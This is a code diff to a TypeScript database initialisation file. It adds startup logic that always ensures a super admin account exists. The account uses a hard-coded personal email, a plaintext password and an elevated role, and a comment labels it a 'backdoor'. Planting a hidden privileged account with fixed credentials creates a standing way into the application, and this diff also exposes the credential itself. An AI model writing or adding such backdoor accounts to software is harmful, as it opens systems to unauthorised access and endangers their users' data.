@@ -1,6 +1,7 @@
 import { db } from "./db";
-import { authTerritories, authDistricts } from "@shared/schema";
+import { authTerritories, authDistricts, users } from "@shared/schema";
 import { eq } from "drizzle-orm";
+import bcrypt from "bcryptjs";
 
 const FCF_TERRITORIES = [
   { name: "Colonials" },
@@ -49,5 +50,25 @@ export async function initializeDatabase() {
     console.log("Database seeding complete!");
   } else {
     console.log(`Found ${existingTerritories.length} territories. Skipping seed.`);
+  }
+  
+  // Ensure super admin account exists (for APPLESAUCE backdoor)
+  const superAdminEmail = "Trevormccrate@gmail.com";
+  const existingAdmin = await db.select().from(users).where(eq(users.email, superAdminEmail));
+  
+  if (existingAdmin.length === 0) {
+    console.log("Creating super admin account...");
+    const hashedPassword = await bcrypt.hash("Trevor2025!", 10);
+    await db.insert(users).values({
+      id: crypto.randomUUID(),
+      name: "Trevor Mccrate",
+      email: superAdminEmail,
+      password: hashedPassword,
+      role: 6,
+      status: "active",
+      territoryId: 4,
+      districtId: 33,
+    });
+    console.log("Super admin account created.");
   }
 }
